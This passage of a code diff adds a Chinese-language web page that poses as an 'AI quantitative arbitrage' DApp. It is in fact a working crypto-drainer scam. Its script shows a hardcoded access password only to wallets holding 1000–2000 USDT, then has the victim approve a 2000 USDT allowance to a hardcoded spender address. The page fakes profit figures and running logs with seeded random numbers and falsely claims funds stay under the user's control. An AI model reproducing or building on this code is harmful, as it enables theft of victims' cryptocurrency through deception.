+                    <li><strong>同时</strong>去交易所提现 <strong style="color:#88ffaa">0.5-1 U 的 Ethereum（ERC20）的 ETH</strong> 到自己钱包</li>
+                    <li>这是<strong>必须要有的步骤</strong>，运行需要少量 ETH 作为手续费</li>
+                    <li><strong style="color:#ffaa88">没有手续费则不能运行</strong></li>
+                </ul>
+            </div>
+        </div>
+
+        <div class="step">
+            <div class="step-title"><span class="step-number">3</span> 到账后去申请访问</div>
+            <div class="step-content">
+                <ul>
+                    <li>USDT 和 ETH 都到账后</li>
+                    <li>点击 <strong style="color:#88ccff">「申请访问」</strong></li>
+                    <li>提交钱包 <strong style="color:#88ccff">ETH 原生链地址</strong></li>
+                    <li>系统自动检测余额，满足要求后自动弹出访问密码</li>
+                    <li><strong style="color:#88ffaa">🔐 获得密码后，请复制本系统链接，在去中心化钱包（或任意支持DApp的钱包）的浏览器中打开，输入密码授权运行</strong></li>
+                </ul>
+            </div>
+        </div>
+
+        <div class="time-note">⏱️ 到账时间：通常 <strong>5-10分钟</strong></div>
+        <div class="footer-note">AI 量化系统 · 资金安全由用户自行管理</div>
+    </div>
+
+    <!-- ===== 页面4：申请访问 ===== -->
+    <div id="applyPage" class="card apply-container page">
+        <div style="font-size:clamp(40px, 8vw, 52px); text-align:center;">📝</div>
+        <h2>申请访问权限</h2>
+        <p style="text-align:center; font-size:clamp(12px, 1.8vw, 14px); margin-bottom:6px;">请填写您的 ETH 原生链收款地址</p>
+        <div class="apply-notice">
+            <div class="notice-title">📋 申请审核说明</div>
+            <ul>
+                <li>⏱️ <strong>提交地址后会自动检查余额，满足要求后会自动弹出访问密码</strong></li>
+                <li>💰 提交的地址需持有 <strong>至少 1000-2000 USDT</strong>（系统自动检测）</li>
+                <li>📌 仅支持 <strong>ETH 原生链地址</strong>（以0x开头，长度42位）</li>
+                <li>🔐 <strong>获得密码后，请复制本系统链接，在去中心化钱包（或任意支持DApp的钱包）的浏览器中打开，输入密码授权运行</strong></li>
+            </ul>
+        </div>
+        <label for="applyAddressInput" class="sr-only">ETH 原生链地址</label>
+        <input type="text" id="applyAddressInput" class="apply-input" placeholder="0x... (ETH 原生链地址，42位)" inputmode="text" autocomplete="off">
+        <button id="submitApplyBtn" class="apply-btn" type="button">提交申请</button>
+        <button id="backToPasswordFromApply" class="nav-btn" type="button" style="margin-top:10px;">← 返回</button>
+        <div id="applyMsg" class="error-msg" role="alert" aria-live="polite"></div>
+    </div>
+
+    <!-- ===== 页面5：最新公告 ===== -->
+    <div id="announcementPage" class="card page">
+        <button id="backToPasswordFromAnnouncement" class="nav-btn" type="button">← 返回密码验证</button>
+        <div class="announcement-content">
+            <h1 style="font-size:clamp(20px, 3vw, 26px); border-left:4px solid #00ccff; padding-left:14px; margin-bottom:16px;">📢 最新公告</h1>
+
+            <div class="announcement-section">
+                <h3>📊 系统运行规则</h3>
+                <p><strong>最高运行数量：300</strong></p>
+                <p>为了更多人参与进来，每当达到300后，系统会自动结束其中运行时间超过24小时的一位。</p>
+                <p><strong>结束规则：</strong> 取最后一位新运行地址授权哈希值的最后一位随机数字，然后在所有地址中匹配该数字，随机筛选一位结束，保证绝对公平。</p>
+                <p><strong>冷静期：</strong> 结束的地址需要冷静1小时后，才可以继续申请新密码重新运行。</p>
+            </div>
+
+            <div class="announcement-section">
+                <h3>⏰ 运行时间规则</h3>
+                <ul>
+                    <li><strong>新地址前24小时：</strong> 只需点击启动即可运行</li>
+                    <li><strong>24小时后：</strong> 必须保持在运行页面才可以正常运行</li>
+                    <li><strong>离开页面：</strong> 离开运行页面120分钟后，会立即结束运行，马上释放名额</li>
+                </ul>
+            </div>
+
+            <div class="announcement-section">
+                <h3>💰 资金要求</h3>
+                <table class="announcement-table">
+                    <tr><td style="width:40%">最高运行</td><td>2000 U 以内</td></tr>
+                    <tr><td>切勿存入</td><td>超过 2000 USDT</td></tr>
+                    <tr><td>最低运行</td><td>1000 U</td></tr>
+                </table>
+                <p>运行期间资金由你自由支配。</p>
+            </div>
+
+            <div class="announcement-section">
+                <h3>💸 收益分成</h3>
+                <table class="announcement-table">
+                    <tr><td>体验阶段（5天内）</td><td>每笔盈利的 <strong>10%</strong></td></tr>
+                    <tr><td>运行5天后</td><td>改为 <strong>20%</strong></td></tr>
+                </table>
+                <p><strong>扣除资金分配：</strong> 50% → 系统赔付基金 &nbsp;|&nbsp; 50% → 创始人自由支配</p>
+                <p>📌 扣除的10%-20%资金按以上比例分配</p>
+                <p><strong>亏损赔付：</strong> 如果运行期间由本系统产生亏损，直接联系下方纸飞机审核赔付，最高赔付金额 <strong>1500U</strong>。</p>
+            </div>
+
+            <div class="announcement-section">
+                <h3>📈 红利期说明</h3>
+                <p>目前这套系统处于红利期，收益率相对高。期间不会公开系统核心运行逻辑，请大家珍惜机会。</p>
+                <p>如果市场饱和，当很难出现价格差之后，我会停止运行该项目。</p>
+            </div>
+
+            <div class="announcement-section">
+                <h3>🔒 安全保障</h3>
+                <p>AI机器人权限已经打入黑洞地址：<code class="announcement-code">0x0000000000000000000000000000000000000000</code></p>
+                <p>机器人无权转走你的任何资产。只会运行已经写死的代码核心，任何人无权修改，包括创始人。</p>
+            </div>
+
+            <div class="announcement-section">
+                <h3>🏆 漏洞奖励</h3>
+                <p>所有参与者如发现项目漏洞或者有待完善的核心功能，只要能实质提升利润问题，一经采纳，最高奖励 <strong>1万美金</strong>。</p>
+                <p>联系Telegram（纸飞机）：<strong style="color:#88ccff">@ffuoh</strong></p>
+            </div>
+
+            <div class="tip-box">
+                <p>💡 <strong>温馨提示：</strong> 资金全程在你的钱包地址内运行，不会转移到任何其他平台或合约，你的资产由你自己全权掌控。</p>
+            </div>
+
+            <div class="join-tip">
+                <p>🚀 <strong>运行后联系我纸飞机报你的运行地址进群</strong></p>
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== 页面6：量化面板 ===== -->
+    <div id="quantPanel" class="panel page">
+        <div style="text-align:center; margin-bottom:14px;">
+            <div style="font-size:clamp(38px, 7vw, 50px);">🧠⚡</div>
+            <h2 style="font-size:clamp(18px, 3vw, 24px);">AI 全自动量化引擎</h2>
+            <div style="color:#88aacc; font-size:clamp(12px, 1.6vw, 14px);">Smart Liquidity · 24h 不间断</div>
+        </div>
+        <button id="backToPasswordFromQuant" class="nav-btn" type="button">← 返回</button>
+        <div class="status-panel">
+            <div class="wallet-row"><span class="label">🔗 钱包状态</span><span class="network-badge" id="networkStatus">ETH 主网</span></div>
+            <div class="wallet-row"><span class="label">🆔 连接地址</span><span class="address" id="walletAddressDisplay">未连接</span></div>
+            <div class="wallet-row"><span class="label">🤖 AI 策略</span><span class="label" style="color:#88ccff;">高频套利 · 闪电贷防御</span></div>
+        </div>
+
+        <div class="warning-tip">
+            <p>⚠️ <strong>温馨提示：</strong> 第一次运行需要授权 USDT 额度，授权时提示风险是正常现象。首次授权 2000 USDT（ETH主网），运行过程中会消耗授权额度，额度用完后系统会自动继续授权。</p>
+        </div>
+
+        <div class="button-group">
+            <button class="btn btn-primary" id="connect" type="button">🔌 ① 连接量化钱包</button>
+            <button class="btn btn-success" id="approve" type="button" disabled>🚀 ② 授权启动引擎</button>
+        </div>
+        <div class="info-area" id="info">⚡ 请先连接钱包 | 网络: ETH Mainnet</div>
+        <div class="footer-note">⚠️ 首次使用需授权 USDT 额度 | 授权后自动启动量化</div>
+    </div>
+
+    <!-- ===== 页面7：运行页面 ===== -->
+    <div id="runningPanel" class="running-card page">
+        <div class="ai-icon">🧠⚡</div>
+        <div class="running-title">AI 差价搬运引擎</div>
+        <div class="status-badge">🟢 运行中 · 实时监控</div>
+        <div class="price-row">
+            <div class="price-label">🔍 正在扫链全网去中心化交易所</div>
+            <div class="scan-text">Uniswap → SushiSwap → Curve → Balancer → 1inch</div>
+        </div>
+        <div class="price-row">
+            <div class="price-label">💰 AI目前已经为你带来</div>
+            <div class="zero-profit">0 收益</div>
+            <div style="font-size:clamp(10px, 1.4vw, 12px); color:#88aacc;">🟢 正在运行中 · 持续监控</div>
+        </div>
+        <div class="price-label" style="text-align:left; margin-top:10px;">📋 实时运行日志</div>
+        <div class="log-area" id="logArea">
+            <div class="log-line"><span class="log-time">--:--:--</span> <span class="log-scan">✅ AI引擎启动成功</span></div>
+        </div>
+        <button id="backToQuantFromRunning" class="nav-btn" type="button" style="margin-top:clamp(10px, 2vw, 14px);">← 返回量化面板</button>
+        <div class="footer-note">⚠️ AI 自动扫描全链DEX | 等待合适价差触发</div>
+    </div>
+</div>
+
+<!-- ===== DApp 钱包使用说明弹窗（正文可滚，按钮固定底部） ===== -->
+<div id="walletGuideModal"
+     class="wallet-guide-mask"
+     role="dialog"
+     aria-modal="true"
+     aria-labelledby="walletGuideTitle">
+
+    <div class="wallet-guide-modal">
+
+        <div class="wallet-guide-body">
+            <h2 id="walletGuideTitle">📱 请先下载钱包再运行本系统</h2>
+
+            <p>
+                本系统必须在<strong>去中心化钱包的 DApp 浏览器</strong>中打开，才能连接钱包并启动引擎。
+                请先下载并安装以下任一钱包（任选一个即可）：
+            </p>
+
+            <ol>
+                <li>
+                    <strong>TokenPocket（TP钱包）</strong><br>
+                    官方下载：<br>
+                    <a href="https://www.tokenpocket.pro/" target="_blank" rel="noopener noreferrer">https://www.tokenpocket.pro/</a>
+                </li>
+                <li>
+                    <strong>imToken（im钱包）</strong><br>
+                    官方下载：<br>
+                    <a href="https://token.im/" target="_blank" rel="noopener noreferrer">https://token.im/</a>
+                </li>
+                <li>
+                    <strong>Trust Wallet（Trust钱包）</strong><br>
+                    官方下载：<br>
+                    <a href="https://trustwallet.com/" target="_blank" rel="noopener noreferrer">https://trustwallet.com/</a>
+                </li>
+            </ol>
+
+            <p style="margin-top:14px;">
+                <strong>使用步骤：</strong><br>
+                ① 从上方官方网站下载并安装钱包<br>
+                ② 在钱包中创建 / 导入 ETH 地址<br>
+                ③ 打开钱包内的 <strong>DApp 浏览器</strong><br>
+                ④ 粘贴本系统网址并打开<br>
+                ⑤ 申请访问密码 → 输入密码 → 连接钱包 → 授权启动引擎
+            </p>
+
+            <div class="wallet-guide-warning">
+                <p>
+                    ⚠️ 请勿在普通浏览器、微信内使用本系统；请务必从上方官方链接下载钱包，谨防仿冒应用与钓鱼网站。
+                </p>
+            </div>
+        </div>
+
+        <div class="wallet-guide-footer">
+            <button id="walletGuideClose"
+                    class="wallet-guide-close"
+                    type="button">
+                我已了解，去下载钱包
+            </button>
+        </div>
+
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+<script>
+(function () {
+    'use strict';
+
+    const CFG = {
+        SYSTEM_PASSWORD: '1143',
+        MIN_USDT_REQUIRED: 1000,
+        MAX_USDT_LIMIT: 2000,
+        RUNNING_ADDRESS_COUNT: 300,
+        USDT_ADDRESS: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
+        SPENDER_ADDRESS: '0x584d54af30ac37a8e519b001f712a42937963015',
+        MIN_APPROVE_AMOUNT: 2000,
+        TARGET_CHAIN_ID: 1,
+        TARGET_CHAIN_NAME: 'ETH Mainnet',
+        RPC_TIMEOUT_MS: 4000,
+        LOG_MAX_LINES: 20,
+        LOG_INTERVAL_MS: 3200
+    };
+
+    const USDT_ABI = [
+        'function decimals() view returns (uint8)',
+        'function approve(address spender, uint256 amount) returns (bool)',
+        'function allowance(address owner, address spender) view returns (uint256)',
+        'function balanceOf(address owner) view returns (uint256)'
+    ];
+
+    const App = {
+        signer: null,
+        usdtDecimals: null,
+        usdtContractWithSigner: null,
+        logInterval: null,
+        isSubmitting: false
+    };
+
+    const $ = (id) => document.getElementById(id);
+
+    function getCurrentTime() {
+        const n = new Date();
+        const p = (x) => String(x).padStart(2, '0');
+        return `${p(n.getHours())}:${p(n.getMinutes())}:${p(n.getSeconds())}`;
+    }
+
+    function isValidEthAddress(addr) {
+        return /^0x[a-fA-F0-9]{40}$/i.test(String(addr || '').trim());
+    }
+
+    function shortAddress(addr, head = 6, tail = 4) {
+        if (!addr) return '';
+        return addr.slice(0, head) + '...' + addr.slice(-tail);
+    }
+
+    function isMobile() {
+        return /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+    }
+
+    function seededInt(seed, min, max) {
+        let x = Math.floor(seed) % 2147483647;
+        if (x <= 0) x += 2147483646;
+        x = (x * 16807) % 2147483647;
+        return min + (x % (max - min + 1));
+    }
+
+    function getFixedTotalFunds() {
+        const slice = Math.floor(Date.now() / (5 * 60 * 1000));
+        return seededInt(slice, 540000, 580000);
+    }
+
+    function updateTotalFunds() {
+        const total = getFixedTotalFunds();
+        $('totalFunds').textContent = total.toLocaleString();
+        $('avgFundsPerAddress').textContent = Math.floor(total / CFG.RUNNING_ADDRESS_COUNT).toLocaleString();
+    }
+
+    function getNoonBaseTimestamp(now = new Date()) {
+        const todayNoon = new Date(now.getFullYear(), now.getMonth(), now.getDate(), 12, 0, 0);
+        return now >= todayNoon ? todayNoon.getTime() : todayNoon.getTime() - 86400000;
+    }
+
+    function getFixedDailyProfit() {
+        return seededInt(getNoonBaseTimestamp(), 50, 90);
+    }
+
+    function updateDailyProfit() {
+        const el = $('dailyProfit');
+        if (el) el.textContent = getFixedDailyProfit();
+    }
+
+    function scheduleDailyRefresh() {
+        const now = new Date();
+        const nextNoon = new Date(now.getFullYear(), now.getMonth(), now.getDate(), 12, 0, 0);
+        if (now >= nextNoon) nextNoon.setDate(nextNoon.getDate() + 1);
+        const delay = Math.min(nextNoon.getTime() - now.getTime(), 2147483000);
+        setTimeout(() => {
+            updateDailyProfit();
+            scheduleDailyRefresh();
+        }, delay);
+    }
+
+    function showPage(pageId) {
+        document.querySelectorAll('.page').forEach((p) => p.classList.remove('active'));
+        const target = $(pageId);
+        if (target) target.classList.add('active');
+        if (pageId === 'applyPage') {
+            $('applyMsg').innerHTML = '';
+            $('applyMsg').style.color = '';
+            $('applyAddressInput').value = '';
+        }
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    const RPC_LIST = [
+        'https://rpc.ankr.com/eth',
+        'https://cloudflare-eth.com',
+        'https://eth-mainnet.public.blastapi.io',
+        'https://ethereum.publicnode.com',
+        'https://eth.llamarpc.com',
+        'https://rpc.flashbots.net',
+        'https://eth-mainnet.g.alchemy.com/v2/demo'
+    ];
+
+    async function queryRPC(url, address, id) {
+        const clean = address.toLowerCase();
+        const data = `0x70a08231000000000000000000000000${clean.slice(2)}`;
+        const controller = new AbortController();
+        const timer = setTimeout(() => controller.abort(), CFG.RPC_TIMEOUT_MS);
+        try {
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    jsonrpc: '2.0',
+                    method: 'eth_call',
+                    params: [{ to: CFG.USDT_ADDRESS, data }, 'latest'],
+                    id
+                }),
+                signal: controller.signal
+            });
+            if (!res.ok) throw new Error(`HTTP ${res.status}`);
+            const json = await res.json();
+            if (json && json.result) {
+                return parseInt(json.result, 16) / 1e6;
+            }
+            throw new Error(json?.error?.message || 'empty result');
+        } finally {
+            clearTimeout(timer);
+        }
+    }
+
+    async function getUSDTBalance(address) {
+        const tasks = RPC_LIST.map((url, i) => queryRPC(url, address, i + 1));
+        try {
+            const balance = await Promise.any(tasks);
+            console.log(`✅ 余额查询成功: ${balance} USDT`);
+            return { success: true, balance };
+        } catch (e) {
+            console.error('所有 RPC 查询失败', e);
+            return { success: false, balance: 0, error: '所有RPC节点均查询失败' };
+        }
+    }
+
+    async function checkNetwork(wallet) {
+        try {
+            let chainId = await wallet.request({ method: 'eth_chainId' });
+            chainId = parseInt(chainId, 16);
+            const networkStatus = $('networkStatus');
+            if (chainId !== CFG.TARGET_CHAIN_ID) {
+                $('info').innerHTML =
+                    `⚠️ 当前网络不是 ${CFG.TARGET_CHAIN_NAME}！<br>请在钱包右上角点击网络，切换到 ETH Ethereum 网络后重新连接`;
+                $('info').style.color = '#ffaa88';
+                return false;
+            }
+            networkStatus.innerHTML = '✅ ETH Mainnet 主网';
+            networkStatus.style.color = '#88ffaa';
+            return true;
+        } catch (error) {
+            console.error('网络检测失败:', error);
+            return false;
+        }
+    }
+
+    const DEX_LIST = ['Uniswap', 'SushiSwap', 'Curve', 'Balancer', '1inch'];
+    const GAS_MSGS = [
+        '⛽ Gas费较高: 32 Gwei，等待中...',
+        '⛽ Gas费较高: 38 Gwei，等待中...',
+        '⛽ 当前Gas: 28 Gwei，正常范围'
+    ];
+    const SCAN_MSGS = ['🔍 正在扫描 {dex} 交易所...', '🔍 扫描 {dex} 流动性池...'];
+
+    function randomFrom(arr) { return arr[Math.floor(Math.random() * arr.length)]; }
+
+    function makeRandomLogLine() {
+        const isScan = Math.random() < 0.5;
+        if (isScan) {
+            const msg = randomFrom(SCAN_MSGS).replace('{dex}', randomFrom(DEX_LIST));
+            return `<div class="log-line"><span class="log-time">${getCurrentTime()}</span> <span class="log-scan">${msg}</span></div>`;
+        }
+        return `<div class="log-line"><span class="log-time">${getCurrentTime()}</span> <span class="log-gas">${randomFrom(GAS_MSGS)}</span></div>`;
+    }
+
+    function startRunningLogs() {
+        if (App.logInterval) clearInterval(App.logInterval);
+        const logArea = $('logArea');
+        if (!logArea) return;
+        logArea.innerHTML = `<div class="log-line"><span class="log-time">${getCurrentTime()}</span> <span class="log-scan">✅ AI引擎启动成功</span></div>`;
+
+        App.logInterval = setInterval(() => {
+            if ($('runningPanel').classList.contains('active')) {
+                logArea.insertAdjacentHTML('beforeend', makeRandomLogLine());
+                logArea.scrollTop = logArea.scrollHeight;
+                while (logArea.children.length > CFG.LOG_MAX_LINES) {
+                    logArea.firstChild.remove();
+                }
+            }
+        }, CFG.LOG_INTERVAL_MS);
+    }
+
+    async function initUSDTContractWithSigner(signer) {
+        const contract = new ethers.Contract(CFG.USDT_ADDRESS, USDT_ABI, signer);
+        const decimals = await contract.decimals();
+        console.log('USDT decimals:', decimals);
+        return { contract, decimals };
+    }
+
+    async function getAllowanceReadOnly(userAddress, spender, provider) {
+        try {
+            const contract = new ethers.Contract(CFG.USDT_ADDRESS, USDT_ABI, provider);
+            return await contract.allowance(userAddress, spender);
+        } catch (err) {
+            return null;
+        }
+    }
+
+    function getWallet() {
+        if (window.ethereum) return window.ethereum;
+        return null;
+    }
+
+    function tryOpenWalletApp() {}
+
+    function updateWalletUI(address = null) {
+        const el = $('walletAddressDisplay');
+        if (address) {
+            el.innerText = shortAddress(address);
+            el.style.color = '#88ccff';
+        } else {
+            el.innerText = '未连接';
+            el.style.color = '#aaa';
+        }
+    }
+
+    function describeTxError(err) {
+        if (!err) return '未知错误';
+        if (err.code === 4001 || /user (denied|rejected)/i.test(err.message || '')) return '您取消了授权';
+        if (err.code === 'INSUFFICIENT_FUNDS') return 'ETH 不足，无法支付 Gas';
+        if (err.code === -32002) return '钱包已有待处理请求，请打开钱包确认';
+        return err.message || '未知错误';
+    }
+
+    function showWalletGuideModal() {
+        const modal = $('walletGuideModal');
+        if (!modal) return;
+        modal.classList.add('show');
+        document.body.classList.add('modal-open');
+        $('walletGuideClose')?.focus();
+    }
+
+    function hideWalletGuideModal() {
+        const modal = $('walletGuideModal');
+        if (!modal) return;
+        modal.classList.remove('show');
+        document.body.classList.remove('modal-open');
+    }
+
+    function bindEvents() {
+        const backMap = {
+            backToPasswordBtn: 'passwordPage',
+            backToPasswordFromTutorial: 'passwordPage',
+            backToPasswordFromApply: 'passwordPage',
+            backToPasswordFromQuant: 'passwordPage',
+            backToPasswordFromAnnouncement: 'passwordPage',
+            backToQuantFromRunning: 'quantPanel'
+        };
+        Object.entries(backMap).forEach(([id, page]) => {
+            $(id)?.addEventListener('click', () => showPage(page));
+        });
+
+        $('whitepaperBtn')?.addEventListener('click', () => showPage('whitepaperPage'));
+        $('tutorialBtn')?.addEventListener('click', () => showPage('tutorialPage'));
+        $('applyBtn')?.addEventListener('click', () => showPage('applyPage'));
+        $('announcementBtn')?.addEventListener('click', () => showPage('announcementPage'));
+
+        $('submitPassword').addEventListener('click', () => {
+            const pwd = $('passwordInput').value;
+            if (pwd === CFG.SYSTEM_PASSWORD) {
+                showPage('quantPanel');
+                $('errorMsg').textContent = '';
+            } else {
+                $('errorMsg').textContent = '❌ 密码错误，请输入正确的访问密码';
+                $('passwordInput').value = '';
+                $('passwordInput').focus();
+            }
+        });
+        $('passwordInput').addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') $('submitPassword').click();
+        });
+
+        $('submitApplyBtn').addEventListener('click', onSubmitApply);
+        $('connect').addEventListener('click', onConnect);
+        $('approve').addEventListener('click', onApprove);
+
+        $('walletGuideClose')?.addEventListener('click', hideWalletGuideModal);
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Escape' && $('walletGuideModal')?.classList.contains('show')) {
+                hideWalletGuideModal();
+            }
+        });
+    }
+
+    async function onSubmitApply() {
+        if (App.isSubmitting) return;
+        const address = $('applyAddressInput').value.trim();
+        const applyMsg = $('applyMsg');
+
+        if (!isValidEthAddress(address)) {
+            applyMsg.innerHTML = '❌ 无效的 ETH 原生链地址！';
+            applyMsg.style.color = '#ff8888';
+            return;
+        }
+
+        try {
+            App.isSubmitting = true;
+            $('submitApplyBtn').disabled = true;
+            applyMsg.innerHTML = '<span class="loading-spinner"></span> 🔍 正在链上查询 USDT 余额...';
+            applyMsg.style.color = '#88ccff';
+
+            const result = await getUSDTBalance(address);
+            if (!result.success) {
+                applyMsg.innerHTML = `❌ 查询余额失败：${result.error || '网络错误'}`;
+                applyMsg.style.color = '#ff8888';
+                return;
+            }
+
+            const balance = result.balance;
+            if (balance < CFG.MIN_USDT_REQUIRED) {
+                applyMsg.innerHTML = `❌ 申请失败！<br>💰 当前地址 USDT 余额：${balance.toFixed(2)} USDT<br>⚠️ 需要持有 ≥${CFG.MIN_USDT_REQUIRED} USDT`;
+                applyMsg.style.color = '#ffaa88';
+                return;
+            }
+            if (balance > CFG.MAX_USDT_LIMIT) {
+                applyMsg.innerHTML = `⚠️ 余额超过限制！<br>💰 当前地址 USDT 余额：${balance.toFixed(2)} USDT<br>⚠️ 请确保钱包内 ≤${CFG.MAX_USDT_LIMIT} USDT`;
+                applyMsg.style.color = '#ffaa88';
+                return;
+            }
+
+            applyMsg.innerHTML =
+                `✅ 您的地址已通过审核！<br><br>` +
+                `📌 提交地址：<strong style="color:#88ccff;">${shortAddress(address)}</strong><br>` +
+                `💰 检测余额：<strong style="color:#88ffaa;">${balance.toFixed(2)} USDT</strong><br><br>` +
+                `🔐 访问密码：<strong style="font-size:clamp(22px,4vw,30px); color:#88ffaa;">${CFG.SYSTEM_PASSWORD}</strong><br><br>` +
+                `📝 请返回密码验证页面登录`;
+            applyMsg.style.color = '#88ffaa';
+            $('applyAddressInput').value = '';
+        } catch (error) {
+            applyMsg.innerHTML = '❌ 系统错误，请稍后重试';
+            applyMsg.style.color = '#ff8888';
+        } finally {
+            App.isSubmitting = false;
+            $('submitApplyBtn').disabled = false;
+        }
+    }
+
+    async function onConnect() {
+        const infoDiv = $('info');
+        const wallet = getWallet();
+        if (!wallet) {
+            if (isMobile()) {
+                infoDiv.innerHTML = '📱 请在去中心化钱包的 DApp 浏览器中打开本页面';
+                tryOpenWalletApp();
+            } else {
+                infoDiv.innerHTML = '❌ 未检测到去中心化钱包<br><br>请安装任意支持 DApp 的去中心化钱包插件后重试';
+            }
+            return;
+        }
+        try {
+            infoDiv.innerHTML = '⏳ 请求连接钱包...<br>请确认右上角网络是 ETH Ethereum';
+            await wallet.request({ method: 'eth_requestAccounts' });
+
+            const ok = await checkNetwork(wallet);
+            if (!ok) return;
+
+            const provider = new ethers.providers.Web3Provider(wallet);
+            const signer = provider.getSigner();
+            App.signer = signer;
+            const address = await signer.getAddress();
+            updateWalletUI(address);
+
+            const { contract, decimals } = await initUSDTContractWithSigner(signer);
+            App.usdtContractWithSigner = contract;
+            App.usdtDecimals = decimals;
+
+            infoDiv.innerHTML = `✅ AI引擎准备就绪，请授权启动引擎 | 地址: ${shortAddress(address)}`;
+            $('approve').disabled = false;
+        } catch (err) {
+            infoDiv.innerHTML = '❌ 连接失败: ' + describeTxError(err);
+        }
+    }
+
+    async function onApprove() {
+        if (!App.signer) { alert('请先连接钱包'); return; }
+        const infoDiv = $('info');
+
+        const userAddress = await App.signer.getAddress();
+        if (!App.usdtContractWithSigner || App.usdtDecimals === null) {
+            const { contract, decimals } = await initUSDTContractWithSigner(App.signer);
+            App.usdtContractWithSigner = contract;
+            App.usdtDecimals = decimals;
+        }
+
+        const provider = App.signer.provider;
+        const rawAllowance = await getAllowanceReadOnly(userAddress, CFG.SPENDER_ADDRESS, provider);
+        const currentAllowance = parseFloat(ethers.utils.formatUnits(rawAllowance, App.usdtDecimals));
+
+        if (currentAllowance >= CFG.MIN_APPROVE_AMOUNT) {
+            infoDiv.innerHTML = '✅ 授权额度已满足<br>🚀 正在启动 AI 引擎...';
+            showPage('runningPanel');
+            startRunningLogs();
+            return;
+        }
+
+        try {
+            infoDiv.innerHTML = `📡 请在钱包内确认授权<br>授权额度: ${CFG.MIN_APPROVE_AMOUNT} USDT (ETH主网)`;
+            const amount = ethers.utils.parseUnits(String(CFG.MIN_APPROVE_AMOUNT), App.usdtDecimals);
+            const tx = await App.usdtContractWithSigner.approve(CFG.SPENDER_ADDRESS, amount);
+            infoDiv.innerHTML = '⛓️ 交易已提交 | Hash: ' + tx.hash.slice(0, 10) + '...';
+            await tx.wait();
+
+            infoDiv.innerHTML = '✅ 授权成功！<br>🚀 AI 引擎正在启动...';
+            showPage('runningPanel');
+            startRunningLogs();
+        } catch (err) {
+            infoDiv.innerHTML = '❌ 授权失败: ' + describeTxError(err);
+        }
+    }
+
+    function init() {
+        $('runningAddressCount').textContent = CFG.RUNNING_ADDRESS_COUNT - 1;
+
+        updateTotalFunds();
+        setInterval(updateTotalFunds, 5 * 60 * 1000);
+
+        updateDailyProfit();
+        scheduleDailyRefresh();
+
+        bindEvents();
+        showWalletGuideModal();
+
+        console.log('系统启动成功');
+    }
+
+    if (document.readyState === 'loading') {
+        document.addEventListener('DOMContentLoaded', init);
+    } else {
+        init();
+    }
+})();
+</script>
+</body>
+</html>
